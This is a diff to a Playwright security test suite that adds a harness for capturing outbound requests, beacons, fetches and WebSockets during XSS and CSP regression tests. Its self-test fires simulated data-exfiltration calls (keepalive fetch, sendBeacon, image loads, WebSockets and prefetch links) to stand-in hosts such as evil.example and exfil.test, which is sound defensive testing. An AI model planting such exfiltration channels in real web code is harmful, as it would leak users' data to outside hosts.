@@ -313,12 +313,137 @@ async function probeBeaconFired(page: Page, kinds: string[]): Promise<string[]> 
   }, kinds)
 }
 
+interface BeaconLog {
+  sameOrigin: string[]
+  crossOrigin: string[]
+  websockets: string[]
+}
+
+interface FetchExfilLog {
+  sameOrigin: string[]
+  crossOrigin: string[]
+}
+
+const ALLOWED_PUBLIC_IMAGES = new Set(['/logo.svg', '/logo_mono.svg', '/favicon.svg'])
+
+function isAllowedShellRequest(url: string, resourceType: string, baseOrigin: string): boolean {
+  try {
+    const parsed = new URL(url)
+    if (parsed.origin !== baseOrigin) return false
+    const p = parsed.pathname
+    if (resourceType === 'document') {
+      return (
+        p === '/' ||
+        p === '/index.html' ||
+        p.startsWith('/projects/') ||
+        p.startsWith('/login') ||
+        p.startsWith('/settings') ||
+        p.startsWith('/storage') ||
+        p.startsWith('/spaces')
+      )
+    }
+    if (resourceType === 'script') {
+      return p === '/env.js' || p === '/probe-init.js' || p.startsWith('/src/') || p.startsWith('/nm/')
+    }
+    if (resourceType === 'image') {
+      return ALLOWED_PUBLIC_IMAGES.has(p)
+    }
+    return false
+  } catch {
+    return false
+  }
+}
+
+function recordRouteDestination(log: BeaconLog, url: string, baseOrigin: string): void {
+  try {
+    const parsed = new URL(url)
+    if (parsed.origin === baseOrigin) log.sameOrigin.push(url)
+    else log.crossOrigin.push(url)
+  } catch {
+    log.crossOrigin.push(url)
+  }
+}
+
+/**
+ * Capture every non-shell HTTP request, nested beacon, and WebSocket attempt
+ * (openspec fix-test-mechanics-batch-5, Item 2).
+ *
+ * Playwright dispatches `page.route` handlers LIFO (`_routes.unshift`):
+ *   1. Register catch-all `**\/*` FIRST so non-shell HTTP (arbitrary paths/hosts,
+ *      `navigator.sendBeacon`, CSS `background-image`, `<link rel="prefetch">`)
+ *      is fulfilled and classified by destination (`sameOrigin` vs `crossOrigin`),
+ *      while only the measured shell/asset allowlist continues to `serve-src.mjs`.
+ *   2. Register widened `**\/__beacon**` SECOND so nested beacons preempt even
+ *      allowlisted prefixes rather than becoming shadowed dead code.
+ *   3. Attach `page.on('websocket', ...)` (NOT `page.routeWebSocket`, which
+ *      monkey-patches `window.WebSocket` before Blink's CSP check and suppresses
+ *      `connect-src` CSP errors under `CSP=go` and `CSP=nginx`).
+ *
+ * Speculative hints (`<link rel="preconnect">`, `<link rel="dns-prefetch">`)
+ * execute outside Blink's Fetch/CSP pipeline and Playwright's listeners and are
+ * documented as out of harness reach in `web/tests/security/README.md`.
+ */
+async function watchBeacons(page: Page, baseOrigin: string): Promise<BeaconLog> {
+  const log: BeaconLog = { sameOrigin: [], crossOrigin: [], websockets: [] }
+  page.on('websocket', (ws) => {
+    log.websockets.push(ws.url())
+  })
+  // 1. Catch-all registered FIRST (LIFO base fallback).
+  await page.route('**/*', async (route) => {
+    const req = route.request()
+    const u = req.url()
+    if (isAllowedShellRequest(u, req.resourceType(), baseOrigin)) {
+      await route.continue()
+      return
+    }
+    recordRouteDestination(log, u, baseOrigin)
+    await route.fulfill({ status: 200, contentType: 'text/plain', body: 'ok' })
+  })
+  // 2. Widened beacon glob registered SECOND (LIFO preemption over catch-all).
+  await page.route('**/__beacon**', async (route) => {
+    recordRouteDestination(log, route.request().url(), baseOrigin)
+    await route.fulfill({ status: 200, contentType: 'text/plain', body: 'ok' })
+  })
+  return log
+}
+
+/**
+ * Inspect `window.__probeCalls` populated by `probe-init.js`'s patched
+ * `window.fetch` (which intercepts before the browser network layer and Blink
+ * CSP) and return every call outside the measured mock API allowlist.
+ * Malformed/unparseable entries fail closed and are classified as `crossOrigin`.
+ */
+async function readUnexpectedFetchCalls(page: Page, baseOrigin: string): Promise<FetchExfilLog> {
+  const calls = await page.evaluate(() => {
+    // eslint-disable-next-line @typescript-eslint/no-explicit-any
+    const raw = (window as any).__probeCalls
+    return Array.isArray(raw) ? raw.map((x: unknown) => String(x)) : []
+  })
+  const unexpected: FetchExfilLog = { sameOrigin: [], crossOrigin: [] }
+  for (const entry of calls) {
+    try {
+      const parsed = new URL(entry)
+      const isMockApi =
+        parsed.origin === baseOrigin &&
+        (parsed.pathname.startsWith('/api/v1/') || parsed.pathname.startsWith('/testruns/run-probe/'))
+      if (isMockApi) continue
+      if (parsed.origin === baseOrigin) unexpected.sameOrigin.push(entry)
+      else unexpected.crossOrigin.push(entry)
+    } catch {
+      // Fail closed on malformed/unparseable URLs from probe-init.js fallback.
+      unexpected.crossOrigin.push(entry)
+    }
+  }
+  return unexpected
+}
+
 // --- 1. the href-sink stays-rejected regression ----------------------------------
 
 for (const mode of ['go', 'nginx', 'none'] as const) {
   test(`href-sink stays-rejected under CSP=${mode} (run-6 payload)`, async ({ page }) => {
     const errors = watchRuntimeErrors(page)
     await startServer(mode, basePort + { go: 0, nginx: 1, none: 2 }[mode])
+    const beacons = await watchBeacons(page, modePort(mode))
     await openReportMetaTab(page, mode, errors)
 
     // Surface 1 (report.url): header external-report chip MUST be mounted as
@@ -383,6 +508,12 @@ for (const mode of ['go', 'nginx', 'none'] as const) {
     expect.soft(popups, 'no payload navigation may open').toEqual([])
     const fired = await probeBeaconFired(page, ['js-url-ran', 'js-link-ran'])
     expect.soft(fired, 'no payload beacon may fire').toEqual([])
+    const fetchCalls = await readUnexpectedFetchCalls(page, modePort(mode))
+    expect.soft(beacons.sameOrigin, 'zero same-origin HTTP beacons on report route').toEqual([])
+    expect.soft(beacons.crossOrigin, 'zero cross-origin HTTP beacons on report route').toEqual([])
+    expect.soft(beacons.websockets, 'zero WebSocket connections on report route').toEqual([])
+    expect.soft(fetchCalls.sameOrigin, 'zero unexpected same-origin fetch calls on report route').toEqual([])
+    expect.soft(fetchCalls.crossOrigin, 'zero unexpected cross-origin fetch calls on report route').toEqual([])
     expect.soft(errors.pageErrors, 'zero uncaught pageerrors on report route').toEqual([])
     expect.soft(errors.consoleErrors, 'zero console errors on report route').toEqual([])
   })
@@ -394,6 +525,7 @@ for (const mode of ['none', 'go'] as const) {
   test(`stored widget tooltip.formatter renders richText under CSP=${mode} (run-6 PoC)`, async ({ page }) => {
     const errors = watchRuntimeErrors(page)
     await startServer(mode, basePort + { go: 0, nginx: 1, none: 2 }[mode])
+    const beacons = await watchBeacons(page, modePort(mode))
     await openDashboard(page, mode, errors)
 
     // Exercise BOTH sanitizer legs on live canvas richText tooltips:
@@ -440,6 +572,12 @@ for (const mode of ['none', 'go'] as const) {
 
     const fired = await probeBeaconFired(page, ['tooltip-img-ran', 'tooltip-link-ran', 'tooltip-html-img-ran'])
     expect.soft(fired, 'no tooltip payload beacon may fire').toEqual([])
+    const fetchCalls = await readUnexpectedFetchCalls(page, modePort(mode))
+    expect.soft(beacons.sameOrigin, 'zero same-origin HTTP beacons on dashboard route').toEqual([])
+    expect.soft(beacons.crossOrigin, 'zero cross-origin HTTP beacons on dashboard route').toEqual([])
+    expect.soft(beacons.websockets, 'zero WebSocket connections on dashboard route').toEqual([])
+    expect.soft(fetchCalls.sameOrigin, 'zero unexpected same-origin fetch calls on dashboard route').toEqual([])
+    expect.soft(fetchCalls.crossOrigin, 'zero unexpected cross-origin fetch calls on dashboard route').toEqual([])
     expect.soft(errors.pageErrors, 'zero uncaught pageerrors on dashboard route').toEqual([])
     expect.soft(errors.consoleErrors, 'zero console errors (including CSP violations) on dashboard route').toEqual([])
   })
@@ -491,26 +629,6 @@ test('standing CSP: inline script execution is actually blocked under the shippe
 })
 
 // --- 4 & 5. uploaded ECharts attachment regressions (E1–E4) ----------------------
-
-interface BeaconLog {
-  sameOrigin: string[]
-  crossOrigin: string[]
-}
-
-async function watchBeacons(page: Page, baseOrigin: string): Promise<BeaconLog> {
-  const log: BeaconLog = { sameOrigin: [], crossOrigin: [] }
-  await page.route('http://exfil.test/**', async (route) => {
-    log.crossOrigin.push(route.request().url())
-    await route.fulfill({ status: 200, contentType: 'text/plain', body: 'ok' })
-  })
-  await page.route('**/__beacon*', async (route) => {
-    const u = route.request().url()
-    if (u.startsWith(baseOrigin)) log.sameOrigin.push(u)
-    else log.crossOrigin.push(u)
-    await route.fulfill({ status: 200, contentType: 'text/plain', body: 'ok' })
-  })
-  return log
-}
 
 async function openFailAttachmentsTab(
   page: Page,
@@ -801,8 +919,12 @@ for (const mode of ['none', 'go', 'nginx'] as const) {
     }))
     expect.soft(injected.imgs, 'E1-E3: zero injected <img> elements in DOM').toBe(0)
     expect.soft(injected.links, 'E1-E3: zero injected javascript: <a> elements in DOM').toBe(0)
+    const fetchCalls = await readUnexpectedFetchCalls(page, modePort(mode))
     expect.soft(beacons.sameOrigin, 'E1-E3: zero same-origin beacon requests').toEqual([])
     expect.soft(beacons.crossOrigin, 'E1-E3: zero cross-origin beacon requests').toEqual([])
+    expect.soft(beacons.websockets, 'E1-E3: zero WebSocket connections').toEqual([])
+    expect.soft(fetchCalls.sameOrigin, 'E1-E3: zero unexpected same-origin fetch calls').toEqual([])
+    expect.soft(fetchCalls.crossOrigin, 'E1-E3: zero unexpected cross-origin fetch calls').toEqual([])
 
     const fired = await probeBeaconFired(page, [
       'att-run6-img-ran',
@@ -861,9 +983,216 @@ for (const mode of ['none', 'go', 'nginx'] as const) {
       await row.locator('button.att-main').click()
     }
 
+    const fetchCalls = await readUnexpectedFetchCalls(page, modePort(mode))
     expect.soft(beacons.sameOrigin, 'E4: zero same-origin beacons on open or hover').toEqual([])
     expect.soft(beacons.crossOrigin, 'E4: zero cross-origin beacons on open or hover').toEqual([])
+    expect.soft(beacons.websockets, 'E4: zero WebSocket connections on open or hover').toEqual([])
+    expect.soft(fetchCalls.sameOrigin, 'E4: zero unexpected same-origin fetch calls on open or hover').toEqual([])
+    expect.soft(fetchCalls.crossOrigin, 'E4: zero unexpected cross-origin fetch calls on open or hover').toEqual([])
     expect.soft(errors.pageErrors, 'E4: zero uncaught pageerrors').toEqual([])
     expect.soft(errors.consoleErrors, 'E4: zero console errors (including img-src CSP violations)').toEqual([])
+  })
+}
+
+// --- 6. watchBeacons capture harness self-test (BS1–BS4 across CSP modes) --------
+
+for (const mode of ['none', 'go', 'nginx'] as const) {
+  test(`watchBeacons self-test catches all four blind-spot channels under CSP=${mode}`, async ({ page }) => {
+    const errors = watchRuntimeErrors(page)
+    const port = basePort + { go: 0, nginx: 1, none: 2 }[mode]
+    await startServer(mode, port)
+    const origin = modePort(mode)
+    const beacons = await watchBeacons(page, origin)
+    // Stub only /src/main.ts so the self-test runs against the real serve-src
+    // HTML, real shipped CSP header, and real probe-init.js without compiling
+    // the full 5,000-module SPA graph.
+    await page.route(`${origin}/src/main.ts`, (route) =>
+      route.fulfill({ status: 200, contentType: 'text/javascript', body: 'export {}' }),
+    )
+    await page.goto(`${origin}/`, { waitUntil: 'domcontentloaded' })
+    await page.evaluate(() => {
+      // eslint-disable-next-line @typescript-eslint/no-explicit-any
+      ;(window as any).__probeCalls.length = 0
+    })
+
+    // Fire probe exfiltrations across all four blind-spot classes:
+    //   BS1: patched window.fetch (same-origin beacon, cross-origin keepalive,
+    //        arbitrary path) + malformed URL fail-closed check
+    //   BS2: nested /__beacon/nested/* (same-origin, allowlisted-prefix preemption, cross-origin)
+    //   BS3: arbitrary host/path <img> and navigator.sendBeacon
+    //   BS4: WebSocket (same-origin & cross-origin) + <link rel="prefetch">
+    await page.evaluate((p) => {
+      // BS1: patched fetch
+      void fetch('/__beacon?via=bs1-self')
+      void fetch('http://exfil.test/leak-keepalive', { keepalive: true })
+      void fetch('/secret-exfil-fetch')
+      // Synthetic malformed raw entry (verifies readUnexpectedFetchCalls fails closed)
+      // eslint-disable-next-line @typescript-eslint/no-explicit-any
+      ;(window as any).__probeCalls.push('http://[::1')
+
+      // BS2: nested beacon paths (including under allowlisted /projects/ prefix)
+      const imgNestedSame = new Image()
+      imgNestedSame.src = '/__beacon/nested/a'
+      const imgNestedPreempt = new Image()
+      imgNestedPreempt.src = '/projects/__beacon/nested/preempt'
+      const imgNestedCross = new Image()
+      imgNestedCross.src = 'http://other.test/__beacon/nested/b'
+
+      // BS3: arbitrary host/path images + sendBeacon
+      const imgArbSame = new Image()
+      imgArbSame.src = '/secret-exfil.png'
+      const imgArbCross = new Image()
+      imgArbCross.src = 'https://evil.example/leak.png'
+      navigator.sendBeacon('/sb-exfil', 'x')
+      navigator.sendBeacon('https://evil.example/sb', 'x')
+
+      // BS4: WebSocket + <link rel="prefetch">
+      // Use a distinct loopback host (127.0.0.2, cross-origin vs 127.0.0.1) so
+      // cross-origin WebSocket never stalls on external DNS resolution for .test
+      // domains under offline/slow resolvers while still failing connect-src 'self'.
+      try {
+        new WebSocket(`ws://127.0.0.1:${p}/__ws_exfil`)
+      } catch {
+        /* recorded by listener / CSP */
+      }
+      try {
+        new WebSocket('ws://127.0.0.2:18999/ws-leak')
+      } catch {
+        /* blocked by CSP connect-src in go/nginx */
+      }
+      const prefSame = document.createElement('link')
+      prefSame.rel = 'prefetch'
+      prefSame.href = '/prefetch-same'
+      document.head.appendChild(prefSame)
+      const prefCross = document.createElement('link')
+      prefCross.rel = 'prefetch'
+      prefCross.href = 'http://evil.example/prefetch-cross'
+      document.head.appendChild(prefCross)
+    }, port)
+
+    // Poll for the browser's async dispatches (img, sendBeacon, prefetch, WebSocket,
+    // and Blink CSP console errors) instead of a fixed sleep (test-strategy: no oracle
+    // waits on a transient state). Bounded at 5 s (quiet reading ~50 ms -> ~100x margin).
+    // Catch on timeout so the per-channel expect.soft lines below name every missing arm.
+    try {
+      await expect
+        .poll(
+          () => {
+            const hasSame =
+              beacons.sameOrigin.includes(`${origin}/__beacon/nested/a`) &&
+              beacons.sameOrigin.includes(`${origin}/projects/__beacon/nested/preempt`) &&
+              beacons.sameOrigin.includes(`${origin}/secret-exfil.png`) &&
+              beacons.sameOrigin.includes(`${origin}/sb-exfil`) &&
+              beacons.sameOrigin.includes(`${origin}/prefetch-same`)
+            const hasSameWs = beacons.websockets.includes(`ws://127.0.0.1:${port}/__ws_exfil`)
+            const hasCross =
+              mode === 'go'
+                ? errors.consoleErrors.some((e) => e.includes('http://other.test/__beacon/nested/b')) &&
+                  errors.consoleErrors.some((e) => e.includes('https://evil.example/leak.png')) &&
+                  errors.consoleErrors.some((e) => e.includes('https://evil.example/sb')) &&
+                  errors.consoleErrors.some((e) => e.includes('ws://127.0.0.2:18999/ws-leak')) &&
+                  errors.consoleErrors.some((e) => e.includes('http://evil.example/prefetch-cross'))
+                : mode === 'nginx'
+                  ? beacons.crossOrigin.includes('http://other.test/__beacon/nested/b') &&
+                    beacons.crossOrigin.includes('https://evil.example/leak.png') &&
+                    beacons.crossOrigin.includes('https://evil.example/sb') &&
+                    beacons.crossOrigin.includes('http://evil.example/prefetch-cross') &&
+                    errors.consoleErrors.some((e) => e.includes('ws://127.0.0.2:18999/ws-leak'))
+                  : beacons.crossOrigin.includes('http://other.test/__beacon/nested/b') &&
+                    beacons.crossOrigin.includes('https://evil.example/leak.png') &&
+                    beacons.crossOrigin.includes('https://evil.example/sb') &&
+                    beacons.crossOrigin.includes('http://evil.example/prefetch-cross') &&
+                    beacons.websockets.includes('ws://127.0.0.2:18999/ws-leak')
+            return hasSame && hasSameWs && hasCross
+          },
+          { timeout: 5_000, intervals: [50] },
+        )
+        .toBe(true)
+    } catch {
+      /* per-channel expect.soft assertions below report the exact missing arm(s) */
+    }
+
+    // BS1: patched fetch log + malformed-URL fail-closed
+    const fetchCalls = await readUnexpectedFetchCalls(page, origin)
+    expect.soft(fetchCalls.sameOrigin, 'BS1: same-origin fetch beacons caught').toEqual(
+      expect.arrayContaining([`${origin}/__beacon?via=bs1-self`, `${origin}/secret-exfil-fetch`]),
+    )
+    expect.soft(fetchCalls.crossOrigin, 'BS1: cross-origin keepalive fetch + malformed URL fail-closed caught').toEqual(
+      expect.arrayContaining(['http://exfil.test/leak-keepalive', 'http://[::1']),
+    )
+
+    // BS2: nested beacon paths (same-origin always routed; cross-origin routed in none/nginx, CSP-blocked in go)
+    expect.soft(beacons.sameOrigin, 'BS2: nested same-origin & preempted beacon paths caught').toEqual(
+      expect.arrayContaining([`${origin}/__beacon/nested/a`, `${origin}/projects/__beacon/nested/preempt`]),
+    )
+    if (mode === 'go') {
+      expect
+        .soft(
+          errors.consoleErrors.some((e) => e.includes('http://other.test/__beacon/nested/b') && e.includes('img-src')),
+          'BS2 (CSP=go): cross-origin nested beacon blocked by img-src CSP',
+        )
+        .toBe(true)
+    } else {
+      expect
+        .soft(beacons.crossOrigin, `BS2 (CSP=${mode}): cross-origin nested beacon caught`)
+        .toContain('http://other.test/__beacon/nested/b')
+    }
+
+    // BS3: arbitrary host/path img + sendBeacon
+    expect.soft(beacons.sameOrigin, 'BS3: arbitrary same-origin img & sendBeacon caught').toEqual(
+      expect.arrayContaining([`${origin}/secret-exfil.png`, `${origin}/sb-exfil`]),
+    )
+    if (mode === 'go') {
+      expect
+        .soft(
+          errors.consoleErrors.some((e) => e.includes('https://evil.example/leak.png') && e.includes('img-src')),
+          'BS3 (CSP=go): arbitrary cross-origin img blocked by img-src CSP',
+        )
+        .toBe(true)
+      expect
+        .soft(
+          errors.consoleErrors.some((e) => e.includes('https://evil.example/sb') && e.includes('connect-src')),
+          'BS3 (CSP=go): arbitrary cross-origin sendBeacon blocked by connect-src CSP',
+        )
+        .toBe(true)
+    } else {
+      expect.soft(beacons.crossOrigin, `BS3 (CSP=${mode}): arbitrary cross-origin img & sendBeacon caught`).toEqual(
+        expect.arrayContaining(['https://evil.example/leak.png', 'https://evil.example/sb']),
+      )
+    }
+
+    // BS4: WebSocket (same-origin caught by page.on('websocket'); cross-origin caught in none, CSP-blocked in go & nginx)
+    expect
+      .soft(beacons.websockets, 'BS4: same-origin WebSocket caught by page.on(websocket)')
+      .toContain(`ws://127.0.0.1:${port}/__ws_exfil`)
+    if (mode === 'none') {
+      expect
+        .soft(beacons.websockets, 'BS4 (CSP=none): cross-origin WebSocket caught by page.on(websocket)')
+        .toContain('ws://127.0.0.2:18999/ws-leak')
+    } else {
+      expect
+        .soft(
+          errors.consoleErrors.some((e) => e.includes('ws://127.0.0.2:18999/ws-leak') && e.includes('connect-src')),
+          `BS4 (CSP=${mode}): cross-origin WebSocket blocked by native Blink connect-src CSP`,
+        )
+        .toBe(true)
+    }
+
+    // BS4: <link rel="prefetch"> (routed HTTP in Chromium)
+    expect
+      .soft(beacons.sameOrigin, 'BS4: same-origin <link rel="prefetch"> caught by catch-all route')
+      .toContain(`${origin}/prefetch-same`)
+    if (mode === 'go') {
+      expect
+        .soft(
+          errors.consoleErrors.some((e) => e.includes('http://evil.example/prefetch-cross') && e.includes('default-src')),
+          'BS4 (CSP=go): cross-origin <link rel="prefetch"> blocked by default-src CSP',
+        )
+        .toBe(true)
+    } else {
+      expect
+        .soft(beacons.crossOrigin, `BS4 (CSP=${mode}): cross-origin <link rel="prefetch"> caught by catch-all route`)
+        .toContain('http://evil.example/prefetch-cross')
+    }
   })
 }
